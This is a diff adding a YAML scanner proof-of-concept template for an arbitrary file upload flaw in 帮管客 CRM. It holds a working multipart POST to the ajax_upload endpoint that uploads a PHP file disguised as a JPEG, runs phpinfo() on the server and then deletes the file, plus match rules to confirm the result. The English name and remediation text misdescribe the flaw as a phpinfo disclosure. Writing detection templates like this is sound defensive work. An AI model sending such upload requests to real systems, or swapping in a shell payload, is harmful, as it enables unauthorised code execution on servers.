@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1220
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /index.php/upload/ajax_upload
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryv1WbOn5o'
+    PostData: |-
+      ------WebKitFormBoundaryv1WbOn5o
+      Content-Disposition: form-data; name="file"; filename="1.php"
+      Content-Type: image/jpeg
+
+      <?php
+      phpinfo();unlink(__FILE__);
+      ------WebKitFormBoundaryv1WbOn5o--
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 帮管客CRMajax_upload存在任意文件上传漏洞
+    Description: |-
+      帮管客CRM是一款集客户档案、销售记录、业务往来等功能于一体的客户管理系统。帮管客CRM客户管理系统，客户管理，从未如此简单，一个平台满足企业全方位的销售跟进、智能化服务管理、高效的沟通协同、图表化.帮管客CRM ajax_upload_chat、ajax_upload等接口处存在文件上传漏洞，未经授权的攻击者可利用该漏洞获取服务器权限。
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: app="帮管客-CRM"
+  en:
+    Name: CRMajaxupload phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: CRMajaxupload
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
